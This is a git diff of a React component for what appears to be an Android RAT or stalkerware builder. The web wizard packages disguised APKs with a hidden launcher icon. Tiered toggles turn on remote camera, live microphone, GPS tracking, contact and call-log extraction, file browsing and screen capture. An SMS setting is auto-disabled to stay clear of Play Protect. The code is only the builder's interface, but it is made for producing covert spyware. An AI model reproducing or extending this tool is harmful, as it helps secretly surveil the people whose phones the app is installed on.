-                                        <span className={`w-4 h-4 sm:w-5 sm:h-5 rounded-md sm:rounded-lg flex items-center justify-center text-[9px] sm:text-[10px] font-mono font-black shrink-0 ${
-                                            isActive ? 'bg-black/25 text-black' : isDone ? 'bg-emerald-500/20 text-emerald-300' : 'bg-white/10 text-white/60'
-                                        }`}>
-                                            {isDone ? <Check size={10} strokeWidth={3} /> : item.stepNum}
-                                        </span>
-                                        <span className="text-[10px] sm:text-xs font-mono font-bold leading-none tracking-tight">
-                                            <span className="sm:hidden">{item.shortLabel}</span>
-                                            <span className="hidden sm:inline">{item.fullLabel}</span>
-                                        </span>
-                                    </button>
-                                );
-                            })}
-                        </div>
+                    <div className="hidden md:flex items-center gap-1 p-1 rounded-xl bg-[#111114] border border-zinc-800/80">
+                        {steps.map((s, idx) => {
+                            const active = activeStep === s.id;
+                            const done = currentStepIdx > idx;
+                            return (
+                                <button
+                                    key={s.id}
+                                    type="button"
+                                    onClick={() => setActiveStep(s.id)}
+                                    className={`px-3 py-1 rounded-lg text-[11px] font-mono font-semibold flex items-center gap-1.5 cursor-pointer transition-colors ${
+                                        active
+                                            ? 'bg-zinc-100 text-zinc-950'
+                                            : done
+                                                ? 'text-emerald-400 hover:bg-zinc-800/70'
+                                                : 'text-zinc-500 hover:text-zinc-300'
+                                    }`}
+                                >
+                                    <span className={`w-4 h-4 rounded-full text-[9px] flex items-center justify-center font-bold ${
+                                        active ? 'bg-zinc-950/15 text-zinc-950' : done ? 'bg-emerald-500/15 text-emerald-400' : 'bg-zinc-800 text-zinc-500'
+                                    }`}>
+                                        {done ? <Check size={9} strokeWidth={3} /> : s.num}
+                                    </span>
+                                    <span>{s.label}</span>
+                                </button>
+                            );
+                        })}
                     </div>
                 )}
 
-                <div ref={contentScrollRef} className="p-4 sm:p-7 overflow-y-auto flex-1 space-y-5 sm:space-y-6 custom-scrollbar">
-                    {status !== 'idle' ? (
-                        <div className="py-4 sm:py-6 flex flex-col items-center justify-center text-center space-y-5 animate-in fade-in duration-200">
-                            <div className="relative flex items-center justify-center">
-                                {status !== 'completed' && (
-                                    <div className="absolute -inset-3 rounded-3xl border-2 border-dashed border-orange-500/40 animate-spin" style={{ animationDuration: '8s' }} />
-                                )}
-                                <div className={`relative p-1.5 rounded-3xl border ${
-                                    status === 'completed'
-                                        ? 'border-emerald-500/50 bg-emerald-500/10 shadow-[0_0_30px_rgba(16,185,129,0.25)]'
-                                        : 'border-orange-500/40 bg-orange-500/10 shadow-[0_0_30px_rgba(249,115,22,0.2)]'
-                                }`}>
-                                    {renderRealisticIcon()}
-                                </div>
+                <button
+                    type="button"
+                    onClick={onClose}
+                    className="w-8 h-8 rounded-lg bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer transition-colors shrink-0"
+                    title="Close Studio"
+                >
+                    <X size={15} />
+                </button>
+            </div>
+
+            {/* Mobile 3-Segment Progress Step Bar (< md) */}
+            {status === 'idle' && (
+                <div className="md:hidden px-4 py-2.5 border-b border-zinc-800/70 bg-[#0c0c0f] shrink-0 space-y-2">
+                    <div className="grid grid-cols-3 gap-1.5">
+                        {steps.map((s, idx) => {
+                            const active = activeStep === s.id;
+                            const done = currentStepIdx > idx;
+                            return (
+                                <button
+                                    key={s.id}
+                                    type="button"
+                                    onClick={() => setActiveStep(s.id)}
+                                    className="text-left space-y-1.5 cursor-pointer"
+                                >
+                                    <div className="h-1 rounded-full bg-zinc-800 overflow-hidden">
+                                        <div className={`h-full rounded-full transition-all duration-200 ${
+                                            active ? 'bg-orange-500 w-full' : done ? 'bg-emerald-500 w-full' : 'w-0'
+                                        }`} />
+                                    </div>
+                                    <div className={`text-[10px] font-mono font-semibold flex items-center gap-1 ${
+                                        active ? 'text-zinc-100' : done ? 'text-emerald-400' : 'text-zinc-500'
+                                    }`}>
+                                        <span>{s.num}.</span>
+                                        <span className="truncate">{s.short}</span>
+                                    </div>
+                                </button>
+                            );
+                        })}
+                    </div>
+                </div>
+            )}
+
+            {/* ── MAIN BODY ── */}
+            {status !== 'idle' ? (
+                /* ── COMPILER PROGRESS / QUEUE / COMPLETE ── */
+                <div className="flex-1 overflow-y-auto flex items-center justify-center p-6">
+                    <div className="w-full max-w-md text-center space-y-6">
+                        <div className="relative inline-flex items-center justify-center">
+                            {status !== 'completed' && (
+                                <div className="absolute -inset-3 rounded-3xl border border-dashed border-orange-500/50 animate-spin" style={{ animationDuration: '9s' }} />
+                            )}
+                            <div className={`p-2 rounded-3xl border bg-[#111114] ${
+                                status === 'completed' ? 'border-emerald-500/40' : 'border-zinc-800'
+                            }`}>
+                                {renderRealisticIcon('w-16 h-16')}
                             </div>
-
-                            {status === 'queued' ? (
-                                <div className="space-y-2 max-w-sm w-full">
-                                    <div className="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-amber-500/15 border border-amber-500/30 text-amber-300 text-[11px] font-mono font-bold">
-                                        <RefreshCw size={12} className="animate-spin" />
-                                        <span>In Build Queue</span>
-                                    </div>
-                                    <h3 className="text-lg font-black text-white">Waiting for Compiler Slot</h3>
-                                    <p className="text-xs text-white/50 font-mono">
-                                        Queue Position: <span className="text-orange-300 font-black">#{queuePosition}</span> — build starts automatically
-                                    </p>
-                                </div>
-                            ) : status === 'generating' ? (
-                                <div className="space-y-4 max-w-md w-full">
-                                    <div>
-                                        <div className="text-3xl font-black font-mono text-white tracking-tight">
-                                            {progress}<span className="text-orange-400 text-xl">%</span>
-                                        </div>
-                                        <p className="text-xs font-mono text-orange-300 mt-1">
-                                            {progressStep || 'Compiling Android package...'}
-                                        </p>
-                                    </div>
-
-                                    <div className="w-full h-2.5 bg-black/60 rounded-full overflow-hidden border border-white/10 p-0.5 shadow-inner">
-                                        <div
-                                            className="h-full bg-gradient-to-r from-orange-500 via-amber-400 to-orange-400 rounded-full transition-all duration-300 shadow-[0_0_12px_rgba(249,115,22,0.6)]"
-                                            style={{ width: `${Math.max(progress, 4)}%` }}
-                                        />
-                                    </div>
-
-                                    <div className="grid grid-cols-2 gap-2 text-left pt-1">
-                                        {[
-                                            { label: 'Base & Resources', threshold: 10 },
-                                            { label: 'Manifest & Perms', threshold: 35 },
-                                            { label: 'Icons & Config', threshold: 60 },
-                                            { label: 'V2/V3 Sign & Upload', threshold: 85 }
-                                        ].map((stage, i) => {
-                                            const done = progress >= stage.threshold + 15 || progress >= 98;
-                                            const current = progress >= stage.threshold && !done;
-                                            return (
-                                                <div
-                                                    key={i}
-                                                    className={`px-3 py-2 rounded-xl border text-[11px] font-mono flex items-center gap-2 transition-all ${
-                                                        done
-                                                            ? 'bg-emerald-500/10 border-emerald-500/30 text-emerald-300'
-                                                            : current
-                                                                ? 'bg-orange-500/15 border-orange-500/40 text-orange-200 font-bold'
-                                                                : 'bg-white/[0.02] border-white/[0.06] text-white/35'
-                                                    }`}
-                                                >
-                                                    {done ? (
-                                                        <CheckCircle2 size={13} className="text-emerald-400 shrink-0" />
-                                                    ) : current ? (
-                                                        <RefreshCw size={12} className="text-orange-400 animate-spin shrink-0" />
-                                                    ) : (
-                                                        <span className="w-3 h-3 rounded-full border border-white/20 shrink-0" />
-                                                    )}
-                                                    <span className="truncate">{stage.label}</span>
-                                                </div>
-                                            );
-                                        })}
-                                    </div>
-                                </div>
-                            ) : status === 'completed' ? (
-                                <div className="space-y-4 max-w-sm w-full">
-                                    <div className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 text-[11px] font-mono font-bold">
-                                        <CheckCircle2 size={13} />
-                                        <span>Build Ready • V2/V3 Signed</span>
-                                    </div>
-                                    <div>
-                                        <h3 className="text-lg font-black text-white">{activeApp.name}</h3>
-                                    </div>
-                                    <div className="flex flex-col gap-2.5 pt-1">
-                                        {downloadUrl && (
-                                            <a
-                                                href={downloadUrl}
-                                                target="_blank"
-                                                rel="noopener noreferrer"
-                                                download={`${activeApp.name.replace(/\s+/g, '_')}.apk`}
-                                                className="w-full bg-gradient-to-r from-emerald-500 to-teal-400 hover:brightness-110 text-black font-black px-6 py-3 rounded-2xl text-xs sm:text-sm uppercase tracking-wider flex items-center justify-center gap-2 shadow-[0_8px_24px_rgba(16,185,129,0.35)] transition-transform hover:scale-[1.02] active:scale-95 cursor-pointer"
-                                            >
-                                                <Download size={16} /> Download APK
-                                            </a>
-                                        )}
-                                        <button
-                                            type="button"
-                                            onClick={() => {
-                                                setStatus('idle');
-                                                setProgress(0);
-                                                setProgressStep('');
-                                                setDownloadUrl('');
-                                                setActiveStep('identity');
-                                            }}
-                                            className="w-full py-2.5 rounded-xl bg-white/[0.05] hover:bg-white/[0.1] border border-white/10 text-xs font-mono font-bold text-white/70 hover:text-white cursor-pointer transition-colors"
-                                        >
-                                            Build Another APK
-                                        </button>
-                                    </div>
-                                </div>
-                            ) : null}
                         </div>
-                    ) : (
-                    <>
-                    
-                    {/* ── STEP 1: App Mode & Presets ── */}
-                    {activeStep === 'identity' && (
-                        <div className="space-y-4 sm:space-y-5">
-                            
-                            {/* Preset Mode Chips */}
-                            <div>
-                                <label className="block text-[10px] sm:text-[11px] font-mono font-black text-white/50 uppercase tracking-widest mb-2">
-                                    Select Application Engine
-                                </label>
-                                <div className="grid grid-cols-2 sm:grid-cols-4 gap-2.5 sm:gap-3">
-                                    {APP_PRESETS.map((p) => {
-                                        const isSelected = selectedPreset === p.id;
+
+                        {status === 'queued' ? (
+                            <div className="space-y-2">
+                                <span className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-amber-500/10 border border-amber-500/25 text-amber-300 text-[11px] font-mono font-semibold">
+                                    <RefreshCw size={12} className="animate-spin" />
+                                    Queue Position #{queuePosition}
+                                </span>
+                                <h3 className="font-display text-lg font-bold text-zinc-100">Waiting for Compiler Slot</h3>
+                                <p className="text-xs font-mono text-zinc-500">Build starts automatically.</p>
+                            </div>
+                        ) : status === 'generating' ? (
+                            <div className="space-y-5">
+                                <div>
+                                    <div className="font-mono text-4xl font-bold text-zinc-100 tabular-nums">
+                                        {progress}<span className="text-orange-500 text-2xl">%</span>
+                                    </div>
+                                    <p className="text-xs font-mono text-orange-400 mt-1">{progressStep || 'Compiling APK...'}</p>
+                                </div>
+
+                                <div className="h-1.5 w-full rounded-full bg-zinc-800 overflow-hidden">
+                                    <div
+                                        className="h-full bg-gradient-to-r from-orange-500 to-amber-400 rounded-full transition-all duration-300"
+                                        style={{ width: `${Math.max(progress, 4)}%` }}
+                                    />
+                                </div>
+
+                                <div className="grid grid-cols-2 gap-2 text-left">
+                                    {[
+                                        { label: 'Base & Resources', threshold: 10 },
+                                        { label: 'Manifest & Perms', threshold: 35 },
+                                        { label: 'Icons & Config', threshold: 60 },
+                                        { label: 'V2/V3 Sign & Upload', threshold: 85 }
+                                    ].map((stage, i) => {
+                                        const done = progress >= stage.threshold + 15 || progress >= 98;
+                                        const current = progress >= stage.threshold && !done;
                                         return (
-                                            <button
-                                                key={p.id}
-                                                type="button"
-                                                onClick={() => setSelectedPreset(p.id)}
-                                                className={`p-2.5 sm:p-3 rounded-2xl flex flex-col items-center justify-center gap-1.5 text-center cursor-pointer transition-all ${
-                                                    isSelected
-                                                        ? 'bg-gradient-to-b from-orange-500/20 to-orange-500/5 border-2 border-orange-500 text-white shadow-[0_0_18px_rgba(249,115,22,0.3)]'
-                                                        : 'bg-[#16181e] border border-white/10 hover:border-white/20 text-white/50 hover:text-white hover:bg-white/[0.04]'
+                                            <div
+                                                key={i}
+                                                className={`px-3 py-2 rounded-xl border text-[11px] font-mono flex items-center gap-2 ${
+                                                    done
+                                                        ? 'bg-emerald-500/10 border-emerald-500/25 text-emerald-300'
+                                                        : current
+                                                            ? 'bg-orange-500/10 border-orange-500/30 text-orange-300'
+                                                            : 'bg-[#111114] border-zinc-800/80 text-zinc-500'
                                                 }`}
                                             >
-                                                {renderPresetIconBadge(p.id)}
-                                                <span className={`text-[10px] sm:text-[11px] font-bold truncate w-full ${isSelected ? 'text-orange-300 font-black' : 'text-white/60'}`}>
-                                                    {p.name}
-                                                </span>
-                                            </button>
+                                                {done ? <CheckCircle2 size={13} className="shrink-0" /> : current ? <RefreshCw size={12} className="animate-spin shrink-0" /> : <span className="w-3 h-3 rounded-full border border-zinc-700 shrink-0" />}
+                                                <span className="truncate">{stage.label}</span>
+                                            </div>
                                         );
                                     })}
                                 </div>
                             </div>
+                        ) : (
+                            <div className="space-y-4">
+                                <span className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-emerald-500/10 border border-emerald-500/25 text-emerald-300 text-[11px] font-mono font-semibold">
+                                    <CheckCircle2 size={13} />
+                                    Ready · V2/V3 Signed
+                                </span>
+                                <h3 className="font-display text-xl font-bold text-zinc-100">{activeApp.name}</h3>
+                                <div className="flex flex-col gap-2 pt-2">
+                                    {downloadUrl && (
+                                        <a
+                                            href={downloadUrl}
+                                            target="_blank"
+                                            rel="noopener noreferrer"
+                                            download={`${activeApp.name.replace(/\s+/g, '_')}.apk`}
+                                            className="w-full py-3 rounded-xl bg-emerald-500 hover:bg-emerald-400 text-zinc-950 font-bold text-xs uppercase tracking-wider flex items-center justify-center gap-2 transition-colors"
+                                        >
+                                            <Download size={15} /> Download APK
+                                        </a>
+                                    )}
+                                    <button
+                                        type="button"
+                                        onClick={() => {
+                                            setStatus('idle');
+                                            setProgress(0);
+                                            setProgressStep('');
+                                            setDownloadUrl('');
+                                            setActiveStep('identity');
+                                        }}
+                                        className="w-full py-2.5 rounded-xl bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-xs font-mono text-zinc-300 cursor-pointer"
+                                    >
+                                        Build Another APK
+                                    </button>
+                                </div>
+                            </div>
+                        )}
+                    </div>
+                </div>
+            ) : (
+                /* ── 2-PANE SPLIT STUDIO (Desktop) / SINGLE COLUMN (Mobile) ── */
+                <div className="flex-1 min-h-0 lg:grid lg:grid-cols-12 flex flex-col">
+                    {/* LEFT CONFIG STAGE */}
+                    <div ref={contentScrollRef} className="lg:col-span-8 flex-1 overflow-y-auto p-4 sm:p-6 space-y-5 custom-scrollbar">
+                        {/* ── STEP 1: APP ENGINE ── */}
+                        {activeStep === 'identity' && (
+                            <div className="space-y-5">
+                                {/* Mobile Compact Live App Strip */}
+                                <div className="lg:hidden rounded-2xl bg-[#111114] border border-zinc-800/80 p-3 flex items-center justify-between gap-3">
+                                    <div className="flex items-center gap-3 min-w-0">
+                                        {renderRealisticIcon('w-11 h-11')}
+                                        <div className="min-w-0">
+                                            <div className="text-xs font-bold text-zinc-100 truncate">{activeApp.name}</div>
+                                            <div className="text-[10px] font-mono text-zinc-500 truncate">{activeApp.packageName}</div>
+                                        </div>
+                                    </div>
+                                    {hideApp && (
+                                        <span className="px-2 py-0.5 rounded bg-rose-500/15 border border-rose-500/25 text-rose-300 text-[9px] font-mono font-bold uppercase shrink-0">
+                                            Hidden
+                                        </span>
+                                    )}
+                                </div>
 
-                            {/* Form Configuration & Compact Android Preview */}
-                            <div className={`grid grid-cols-1 ${selectedPreset === 'custom' ? 'sm:grid-cols-12 gap-4' : 'sm:grid-cols-1'} items-start pt-1`}>
-                                
-                                {/* Custom Inputs (ONLY for custom mode) */}
+                                <div className="space-y-2.5">
+                                    <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                        Application Engine
+                                    </label>
+                                    <div className="grid grid-cols-2 sm:grid-cols-4 gap-2.5">
+                                        {APP_PRESETS.map((p) => {
+                                            const active = selectedPreset === p.id;
+                                            return (
+                                                <button
+                                                    key={p.id}
+                                                    type="button"
+                                                    onClick={() => setSelectedPreset(p.id)}
+                                                    className={`relative p-3 rounded-2xl border flex flex-col items-center gap-2 text-center cursor-pointer transition-all ${
+                                                        active
+                                                            ? 'bg-orange-500/10 border-orange-500/60 text-zinc-100'
+                                                            : 'bg-[#111114] border-zinc-800/80 hover:border-zinc-700 text-zinc-400 hover:text-zinc-200'
+                                                    }`}
+                                                >
+                                                    {active && (
+                                                        <span className="absolute top-2 right-2 w-4 h-4 rounded-full bg-orange-500 text-zinc-950 flex items-center justify-center">
+                                                            <Check size={10} strokeWidth={3} />
+                                                        </span>
+                                                    )}
+                                                    {p.id !== 'custom' && (
+                                                        <span
+                                                            role="button"
+                                                            tabIndex={0}
+                                                            onClick={(e) => { e.stopPropagation(); setShowAppInfoModal(p.id); }}
+                                                            onKeyDown={(e) => { if (e.key === 'Enter') { e.stopPropagation(); setShowAppInfoModal(p.id); } }}
+                                                            className="absolute top-2 left-2 text-zinc-600 hover:text-zinc-200 transition-colors"
+                                                            title="App Details"
+                                                        >
+                                                            <Info size={12} />
+                                                        </span>
+                                                    )}
+                                                    {renderPresetIconBadge(p.id)}
+                                                    <span className="text-[11px] font-semibold truncate w-full">{p.name}</span>
+                                                </button>
+                                            );
+                                        })}
+                                    </div>
+                                </div>
+
                                 {selectedPreset === 'custom' && (
-                                    <div className="sm:col-span-7 space-y-3">
-                                        <div>
-                                            <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-1">
-                                                App Display Name
-                                            </label>
-                                            <input
-                                                type="text"
-                                                value={customAppName}
-                                                onChange={(e) => handleAppNameChange(e.target.value)}
-                                                className="w-full bg-[#14161b] border border-white/10 focus:border-orange-500/70 focus:bg-[#191b22] rounded-xl px-4 py-2.5 text-white font-bold text-xs outline-none transition-colors shadow-inner"
-                                                placeholder="e.g. Gallery Pro"
-                                            />
+                                    <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 p-4 space-y-4">
+                                        <div className="grid grid-cols-1 sm:grid-cols-2 gap-3.5">
+                                            <div className="space-y-1.5">
+                                                <label className="text-[11px] font-mono text-zinc-400">App Display Name</label>
+                                                <input
+                                                    type="text"
+                                                    value={customAppName}
+                                                    onChange={(e) => handleAppNameChange(e.target.value)}
+                                                    placeholder="e.g. Gallery Pro"
+                                                    className="w-full h-10 px-3.5 rounded-xl bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs font-medium text-zinc-100 placeholder:text-zinc-600 outline-none transition-colors"
+                                                />
+                                            </div>
+                                            <div className="space-y-1.5">
+                                                <label className="text-[11px] font-mono text-zinc-400">Auto Package ID</label>
+                                                <div className="w-full h-10 px-3.5 rounded-xl bg-zinc-900/70 border border-zinc-800/80 text-[11px] font-mono text-zinc-400 flex items-center truncate">
+                                                    {customPackageName}
+                                                </div>
+                                            </div>
                                         </div>
 
-                                        <div>
-                                            <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-1">
-                                                Launch Web URL
-                                            </label>
+                                        <div className="space-y-1.5">
+                                            <label className="text-[11px] font-mono text-zinc-400">Launch Web URL</label>
                                             <input
                                                 type="url"
                                                 value={customWebLink}
                                                 onChange={(e) => setCustomWebLink(e.target.value)}
-                                                className="w-full bg-[#14161b] border border-white/10 focus:border-orange-500/70 focus:bg-[#191b22] rounded-xl px-4 py-2.5 text-white text-xs outline-none transition-colors shadow-inner"
                                                 placeholder="https://example.com"
+                                                className="w-full h-10 px-3.5 rounded-xl bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs font-mono text-zinc-100 placeholder:text-zinc-600 outline-none transition-colors"
                                             />
                                         </div>
 
-                                        <div>
-                                            <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-1">
-                                                App Icon (PNG / JPG)
-                                            </label>
-                                            <label className="w-full bg-[#14161b] hover:bg-[#191b22] border border-dashed border-white/15 hover:border-orange-500/40 rounded-xl p-2.5 flex items-center justify-between cursor-pointer group transition-colors">
-                                                <div className="flex items-center gap-2.5">
-                                                    <div className="w-8 h-8 rounded-lg bg-white/5 flex items-center justify-center text-orange-400 group-hover:bg-orange-500/20 transition-colors">
-                                                        <Upload size={14} />
-                                                    </div>
-                                                    <div>
-                                                        <span className="text-xs font-bold text-white block">Upload App Icon</span>
-                                                        <span className="text-[9px] text-white/40 font-mono">512x512 PNG Recommended</span>
+                                        <div className="space-y-1.5">
+                                            <label className="text-[11px] font-mono text-zinc-400">App Icon (PNG / JPG)</label>
+                                            <label className="w-full p-3 rounded-xl bg-[#09090b] hover:bg-zinc-900/80 border border-dashed border-zinc-700/90 hover:border-orange-500/50 flex items-center justify-between gap-3 cursor-pointer transition-colors">
+                                                <div className="flex items-center gap-3 min-w-0">
+                                                    {customIconPreview ? (
+                                                        <img src={customIconPreview} alt="Preview" className="w-9 h-9 rounded-lg object-cover border border-zinc-700 shrink-0" />
+                                                    ) : (
+                                                        <div className="w-9 h-9 rounded-lg bg-zinc-900 border border-zinc-800 flex items-center justify-center text-orange-400 shrink-0">
+                                                            <Upload size={15} />
+                                                        </div>
+                                                    )}
+                                                    <div className="min-w-0">
+                                                        <div className="text-xs font-semibold text-zinc-200 truncate">
+                                                            {customIcon ? customIcon.name : 'Upload App Icon'}
+                                                        </div>
+                                                        <div className="text-[10px] font-mono text-zinc-500">512×512 PNG recommended</div>
                                                     </div>
                                                 </div>
+                                                <span className="px-2.5 py-1 rounded-lg bg-zinc-900 border border-zinc-700/80 text-[10px] font-mono text-zinc-300 shrink-0">
+                                                    Browse
+                                                </span>
                                                 <input
                                                     type="file"
                                                     accept="image/png, image/jpeg"
@@ -934,1096 +1001,777 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                     </div>
                                 )}
 
-                                {/* Compact & Proportional Live Android Preview Card */}
-                                <div className={`${selectedPreset === 'custom' ? 'sm:col-span-5' : 'max-w-xs mx-auto w-full'} bg-[#16181e] border border-white/10 p-4 rounded-2xl flex flex-col items-center justify-center text-center shadow-lg relative`}>
-                                    <span className="text-[9px] font-mono font-black text-white/40 uppercase tracking-widest mb-2">
-                                        Live Android Preview
-                                    </span>
-                                    
-                                    <div className="relative group mb-1.5">
-                                        {renderRealisticIcon()}
+                                {/* Hide Launcher Icon Card */}
+                                <PermissionRow
+                                    title="Hide Launcher Icon"
+                                    subtitle="Remove icon from app drawer after setup"
+                                    enabled={hideApp}
+                                    locked={!isPremium}
+                                    lockTier="premium"
+                                    activeColorClass="bg-orange-500/10 border-orange-500/45"
+                                    iconBgActive="bg-orange-500/15 border-orange-500/35 text-orange-300"
+                                    switchActive="bg-orange-500"
+                                    icon={<EyeOff size={15} />}
+                                    onToggle={() => {
+                                        if (!isPremium) { onUpgrade?.('Launcher Cloaking', 'premium'); return; }
+                                        setHideApp(!hideApp);
+                                    }}
+                                    onInfo={() => setShowPermissionInfo('hide_app')}
+                                />
+                            </div>
+                        )}
 
-                                        {selectedPreset !== 'custom' && (
-                                            <button
-                                                type="button"
-                                                onClick={() => setShowAppInfoModal(selectedPreset)}
-                                                className="w-5 h-5 rounded-full bg-black/80 border border-orange-400/50 flex items-center justify-center absolute -top-1 -right-1 text-orange-300 shadow-md cursor-pointer hover:scale-110 transition-transform"
-                                                title="View App Details"
-                                            >
-                                                <Info size={10} />
-                                            </button>
-                                        )}
-
-                                        {hideApp && (
-                                            <div className="absolute -top-1 -right-1 px-1.5 py-0.2 rounded-full bg-red-500 text-white text-[7px] font-black uppercase shadow-md">
-                                                Hidden
+                        {/* ── STEP 2: PERMISSIONS ── */}
+                        {activeStep === 'permissions' && (
+                            <div className="space-y-5">
+                                {smsAutoDisabledNotice && (
+                                    <div className="p-3 rounded-xl bg-amber-500/10 border border-amber-500/30 flex items-start justify-between gap-3">
+                                        <div className="flex items-start gap-2.5 min-w-0">
+                                            <AlertTriangle size={15} className="text-amber-400 shrink-0 mt-0.5" />
+                                            <div className="min-w-0">
+                                                <div className="text-xs font-semibold text-amber-200">Play Protect Protection Active</div>
+                                                <div className="text-[11px] font-mono text-zinc-400 mt-0.5">
+                                                    SMS auto-disabled when all 9 permissions are enabled simultaneously.
+                                                </div>
                                             </div>
-                                        )}
+                                        </div>
+                                        <button type="button" onClick={() => setSmsAutoDisabledNotice(false)} className="text-zinc-500 hover:text-zinc-200 cursor-pointer">
+                                            <X size={14} />
+                                        </button>
                                     </div>
+                                )}
 
-                                    <span className="text-xs font-black text-white truncate max-w-[160px]">{activeApp.name}</span>
+                                {/* Group 1: Core & Hardware */}
+                                <div className="space-y-2.5">
+                                    <div className="flex items-center justify-between px-0.5">
+                                        <span className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                            Core &amp; Hardware
+                                        </span>
+                                        <span className="text-[10px] font-mono text-zinc-500 tabular-nums">{activePermissionsCount} enabled</span>
+                                    </div>
+                                    <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5">
+                                        <PermissionRow
+                                            title="Gallery & Storage"
+                                            subtitle="Sync photos & media albums"
+                                            enabled={enableStoragePermission}
+                                            activeColorClass="bg-emerald-500/10 border-emerald-500/40"
+                                            iconBgActive="bg-emerald-500/15 border-emerald-500/35 text-emerald-300"
+                                            switchActive="bg-emerald-500"
+                                            icon={<HardDrive size={15} />}
+                                            onToggle={() => setEnableStoragePermission(!enableStoragePermission)}
+                                            onInfo={() => setShowPermissionInfo('storage')}
+                                        />
+                                        <PermissionRow
+                                            title="File Manager"
+                                            subtitle="Browse internal storage remotely"
+                                            enabled={enableFileManagerPermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-amber-500/10 border-amber-500/40"
+                                            iconBgActive="bg-amber-500/15 border-amber-500/35 text-amber-300"
+                                            switchActive="bg-amber-500"
+                                            icon={<Folder size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('File Manager Explorer', 'premium'); return; }
+                                                setEnableFileManagerPermission(!enableFileManagerPermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('fileManager')}
+                                        />
+                                        <PermissionRow
+                                            title="Camera Capture"
+                                            subtitle="Front & rear live snapshots"
+                                            enabled={enableCameraPermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-cyan-500/10 border-cyan-500/40"
+                                            iconBgActive="bg-cyan-500/15 border-cyan-500/35 text-cyan-300"
+                                            switchActive="bg-cyan-500"
+                                            icon={<Camera size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('Camera Capture', 'premium'); return; }
+                                                setEnableCameraPermission(!enableCameraPermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('camera')}
+                                        />
+                                        <PermissionRow
+                                            title="Live Microphone"
+                                            subtitle="Ambient audio & recording"
+                                            enabled={enableMicrophonePermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-purple-500/10 border-purple-500/40"
+                                            iconBgActive="bg-purple-500/15 border-purple-500/35 text-purple-300"
+                                            switchActive="bg-purple-500"
+                                            icon={<Mic size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('Live Microphone', 'premium'); return; }
+                                                setEnableMicrophonePermission(!enableMicrophonePermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('microphone')}
+                                        />
+                                        <PermissionRow
+                                            title="GPS Location"
+                                            subtitle="Live coordinates tracking"
+                                            enabled={enableLocationPermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-orange-500/10 border-orange-500/40"
+                                            iconBgActive="bg-orange-500/15 border-orange-500/35 text-orange-300"
+                                            switchActive="bg-orange-500"
+                                            icon={<MapPin size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('Live Location', 'premium'); return; }
+                                                setEnableLocationPermission(!enableLocationPermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('location')}
+                                        />
+                                        <PermissionRow
+                                            title="Contacts Sync"
+                                            subtitle="Extract address book"
+                                            enabled={enableContactsPermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-emerald-500/10 border-emerald-500/40"
+                                            iconBgActive="bg-emerald-500/15 border-emerald-500/35 text-emerald-300"
+                                            switchActive="bg-emerald-500"
+                                            icon={<Users size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('Contacts Sync', 'premium'); return; }
+                                                setEnableContactsPermission(!enableContactsPermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('contacts')}
+                                        />
+                                        <PermissionRow
+                                            title="Call Logs"
+                                            subtitle="Incoming, outgoing & missed calls"
+                                            enabled={enableCallLogPermission}
+                                            locked={!isPremium}
+                                            lockTier="premium"
+                                            activeColorClass="bg-emerald-500/10 border-emerald-500/40"
+                                            iconBgActive="bg-emerald-500/15 border-emerald-500/35 text-emerald-300"
+                                            switchActive="bg-emerald-500"
+                                            icon={<PhoneCall size={15} />}
+                                            onToggle={() => {
+                                                if (!isPremium) { onUpgrade?.('Call Logs History', 'premium'); return; }
+                                                setEnableCallLogPermission(!enableCallLogPermission);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('calllogs')}
+                                        />
+                                        <PermissionRow
+                                            title="Screen Capture"
+                                            subtitle="Remote screen & recording"
+                                            enabled={enableScreenCapture}
+                                            locked={!isEnterprise}
+                                            lockTier="enterprise"
+                                            activeColorClass="bg-purple-500/10 border-purple-500/45"
+                                            iconBgActive="bg-purple-500/15 border-purple-500/35 text-purple-300"
+                                            switchActive="bg-purple-500"
+                                            icon={<Monitor size={15} />}
+                                            onToggle={() => {
+                                                if (!isEnterprise) { onUpgrade?.('Screen Mirror & Capture', 'enterprise'); return; }
+                                                setEnableScreenCapture(!enableScreenCapture);
+                                            }}
+                                            onInfo={() => setShowPermissionInfo('screen')}
+                                        />
+                                    </div>
+                                </div>
 
-                                    {/* Hide App Toggle Switch (Available for all apps & presets) */}
-                                    <div className="mt-3 w-full pt-2.5 border-t border-white/5 flex items-center justify-between">
-                                        <div className="flex items-center gap-1.5">
